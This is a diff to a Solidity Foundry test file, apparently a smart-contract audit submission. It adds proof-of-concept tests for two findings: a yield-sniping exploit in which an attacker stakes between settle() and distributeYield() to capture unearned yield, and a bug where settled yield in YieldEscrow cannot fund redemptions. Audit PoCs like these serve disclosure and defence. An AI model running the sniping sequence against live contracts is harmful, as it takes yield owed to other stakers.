@@ -316,9 +316,122 @@ contract C4Submission is Test {
     // ═══════════════════════════════════════════════════════════
 
     function test_submissionValidity() public {
-        // ─── Placeholder — replace with your PoC ───
-        // _deposit(user1, 10_000e6);
-        // assertEq(usdm.balanceOf(user1), 10_000e6);
-        // assertEq(usdc.balanceOf(address(vault)), 10_000e6);
+        // ═══════════════════════════════════════════════════════
+        //  PoC: Yield Sniping via decoupled settle/distributeYield
+        //  Finding: M-01 — Settled yield captured by late stakers
+        // ═══════════════════════════════════════════════════════
+
+        // ── SETUP: Fund and deposit for User A (incumbent staker) ──
+        _deposit(user1, 1_000e6);  // User A deposits 1000 USDC → gets 1000 USDM
+        _stake(user1, 1_000e6);    // User A stakes 1000 USDM → gets ~1000 sUSDM
+        
+        uint256 userA_sUSDM_before = susdm.balanceOf(user1);
+        console.log("User A sUSDM before settle:", userA_sUSDM_before);
+
+        // ── STEP 1: Operator settles yield (parks 0.3 USDC in YieldEscrow) ──
+        // Mock backing to show surplus: vault has 1000 USDC, USDM supply = 1000
+        // We simulate that strategy earned 0.3 USDC profit over a valid settlement window
+        vm.warp(block.timestamp + 25 hours);
+        vm.startPrank(operator);
+        
+        // Mock L1 backing to create surplus for Gate 3 (distributableSurplus)
+        _mockVaultL1SpotUsdc(1_100e8); // 1100 USDC in L1 spot (8dp)
+        
+        uint256 settledYield = 300_000; // 0.3 USDC
+        // Settle 0.3 USDC as proposed yield
+        // This moves 0.3 USDC from vault → YieldEscrow
+        vault.settle(settledYield);
+        vm.stopPrank();
+        
+        // Verify yield is now in YieldEscrow (visible to attacker)
+        uint256 yieldInEscrow = usdc.balanceOf(address(yieldEscrow));
+        console.log("Yield parked in YieldEscrow:", yieldInEscrow);
+        assertEq(yieldInEscrow, settledYield, "Yield not parked correctly");
+
+        // ── STEP 2: Attacker B observes yield and stakes JUST BEFORE distribution ──
+        _deposit(user2, 1_000e6);  // Attacker deposits 1000 USDC → 1000 USDM
+        _stake(user2, 1_000e6);    // Attacker stakes 1000 USDM → gets sUSDM
+        
+        uint256 userB_sUSDM_after_stake = susdm.balanceOf(user2);
+        uint256 userB_assets_before = susdm.convertToAssets(userB_sUSDM_after_stake);
+        console.log("Attacker B sUSDM after stake (before distribute):", userB_sUSDM_after_stake);
+        console.log("Attacker B assets before distribute:", userB_assets_before);
+
+        // ── STEP 3: Operator distributes yield ──
+        vm.startPrank(operator);
+        vault.distributeYield(); // injects userShare into sUSDM assets
+        vm.stopPrank();
+
+        // ── STEP 4: Verify the exploit ──
+        // With userYieldBps = 70%, 0.21 USDM should be injected into sUSDM
+        // Total sUSDM supply before distribution: ~2000 (A:1000 + B:1000)
+        // B owns ~50% of supply → captures ~0.105 USDM of yield they didn't earn
+        
+        uint256 userA_sUSDM_after = susdm.balanceOf(user1);
+        uint256 userB_sUSDM_after = susdm.balanceOf(user2);
+        uint256 userB_assets_after = susdm.convertToAssets(userB_sUSDM_after);
+        
+        console.log("User A sUSDM after distribute:", userA_sUSDM_after);
+        console.log("Attacker B sUSDM after distribute:", userB_sUSDM_after);
+        console.log("Attacker B assets after distribute:", userB_assets_after);
+        
+        // Calculate B's gain from yield injection in asset terms
+        uint256 userB_gainAssets = userB_assets_after - userB_assets_before;
+        console.log("Attacker B captured yield (in assets):", userB_gainAssets);
+        
+        // ── ASSERT: Attacker captured yield without accrual-period exposure ──
+        // B staked AFTER settle() but BEFORE distributeYield()
+        // B should NOT have received any share of the settled yield
+        // But due to the bug, B receives pro-rata value based on current supply
+        assertGt(userB_gainAssets, 0, "BUG CONFIRMED: Attacker captured yield without earning period exposure");
+        
+        // Optional: Show the unfairness ratio
+        uint256 totalUserYield = (settledYield * config.userYieldBps()) / 10000;
+        uint256 expectedFairShareForB = 0; // B was not staked during accrual period
+        console.log("Total user yield distributed:", totalUserYield);
+        console.log("Expected fair share for B (should be 0):", expectedFairShareForB);
+        console.log("Actual captured by B:", userB_gainAssets);
+    }
+
+    function test_M02_yieldEscrowLiquidity() public {
+        // ═══════════════════════════════════════════════════════════════
+        //  PoC: YieldEscrow liquidity is excluded from redemption funding
+        //  Finding: M-02 — Settled yield cannot be used to cover pending shortfall
+        // ═══════════════════════════════════════════════════════════════
+
+        // ── SETUP: User deposits and creates a large pending redemption obligation ──
+        _deposit(user1, 2_000e6);
+        _requestRedeem(user1, 1_900e6);
+        assertEq(redeemEscrow.shortfall(), 1_900e6, "initial shortfall");
+
+        // ── STEP 1: Operator settles yield while redemption shortfall exists ──
+        vm.warp(block.timestamp + 25 hours);
+        vm.startPrank(operator);
+        _mockVaultL1SpotUsdc(2_100e8);
+        uint256 yieldSettled = 100_000; // 0.1 USDC
+        vault.settle(yieldSettled);
+        vm.stopPrank();
+
+        assertEq(usdc.balanceOf(address(yieldEscrow)), yieldSettled, "yield escrow balance");
+        assertEq(usdc.balanceOf(address(vault)), 1_999_900_000, "vault balance after settle");
+
+        // ── STEP 2: Add a second redemption request to exceed the remaining vault balance ──
+        _requestRedeem(user1, 100e6);
+        assertEq(redeemEscrow.shortfall(), 2_000e6, "shortfall after second request");
+
+        // ── STEP 3: Operator funds redemptions using only vault balance ──
+        vm.startPrank(operator);
+        vault.fundRedemptions(0);
+        vm.stopPrank();
+
+        uint256 remainingShortfall = redeemEscrow.shortfall();
+        uint256 yieldEscrowBalance = usdc.balanceOf(address(yieldEscrow));
+        console.log("RedeemEscrow shortfall after fund:", remainingShortfall);
+        console.log("YieldEscrow balance (trapped):", yieldEscrowBalance);
+
+        assertEq(usdc.balanceOf(address(vault)), 0, "vault should have drained to repay available shortfall");
+        assertEq(remainingShortfall, yieldSettled, "remaining shortfall after funding");
+        assertEq(yieldEscrowBalance, yieldSettled, "yield remains trapped in YieldEscrow");
+        assertEq(remainingShortfall, yieldSettled, "remaining shortfall equals trapped yield");
     }
 }
